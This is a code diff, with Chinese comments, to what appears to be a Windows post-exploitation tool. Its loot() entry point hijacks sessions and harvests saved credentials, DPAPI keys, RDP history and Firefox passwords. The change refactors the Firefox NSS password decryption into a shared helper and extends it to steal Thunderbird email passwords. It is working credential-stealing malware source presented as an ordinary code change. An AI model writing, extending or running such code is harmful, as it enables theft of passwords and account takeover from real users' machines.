@@ -15,17 +15,13 @@ import ctypes
 import ctypes.wintypes as wt
 import json
 import os
-import re
 import struct
 import subprocess
-import sys
 
 # ----------------------------------------------------------------- 助手 ----
 
-
 def _is_win():
     return os.name == "nt"
-
 
 def _fit(s, w):
     """中文按两格算，否则表格会歪。"""
@@ -33,7 +29,6 @@ def _fit(s, w):
     for ch in s:
         vis += 2 if ord(ch) > 0x2E80 else 1
     return s if vis >= w else s + " " * (w - vis)
-
 
 # ---------------------------------------------------------- ① 会话劫持 ----
 
@@ -51,14 +46,12 @@ STATE_NAMES = {
     4: "Disconnected", 5: "Idle", 6: "Listen", 7: "Reset", 8: "Down", 9: "Init",
 }
 
-
 class _WTS_SESSION_INFO(ctypes.Structure):
     _fields_ = [
         ("SessionId", wt.DWORD),
         ("pWinStationName", wt.LPWSTR),
         ("State", ctypes.c_int),
     ]
-
 
 def _wts_lib():
     lib = ctypes.WinDLL("wtsapi32.dll")
@@ -697,14 +690,10 @@ def _ff_dec(key, b64):
         return None
 
 
-def firefox_pass():
-    if not _is_win():
-        return "仅 Windows 支持\n"
-    out = ["===== Firefox 密码 ====="]
-    roaming = os.environ.get("APPDATA", "")
-    root = os.path.join(roaming, "Mozilla", "Firefox", "Profiles")
+def _nss_pass(root, title):
+    out = ["===== %s =====" % title]
     if not os.path.isdir(root):
-        out.append("没有 %s（没装 Firefox 或没跑过）" % root)
+        out.append("没有 %s（没安装或没跑过）" % root)
         return "\n".join(out) + "\n"
 
     total = 0
@@ -756,6 +745,16 @@ def firefox_pass():
     return "\n".join(out) + "\n"
 
 
+def firefox_pass():
+    if not _is_win(): return "仅 Windows 支持\n"
+    return _nss_pass(os.path.join(os.environ.get("APPDATA", ""), "Mozilla", "Firefox", "Profiles"), "Firefox 密码")
+
+
+def thunderbird_pass():
+    if not _is_win(): return "仅 Windows 支持\n"
+    return _nss_pass(os.path.join(os.environ.get("APPDATA", ""), "Thunderbird", "Profiles"), "Thunderbird 邮箱密码")
+
+
 # --------------------------------------------------------------- 入口 ----
 
 def loot(what="all", session=0, dest=0, show=False):
@@ -778,7 +777,8 @@ def loot(what="all", session=0, dest=0, show=False):
     run("dpapi", lambda: dpapi_keys(bool(show)))
     run("rdp", rdp_hist)
     run("firefox", firefox_pass)
+    run("thunderbird", thunderbird_pass)
 
     if not chunks:
-        return "[FAIL] what 只接受 all / session / cred / dpapi / rdp / firefox\n"
+        return "[FAIL] what 只接受 all / session / cred / dpapi / rdp / firefox / thunderbird\n"
     return "\n".join(chunks)
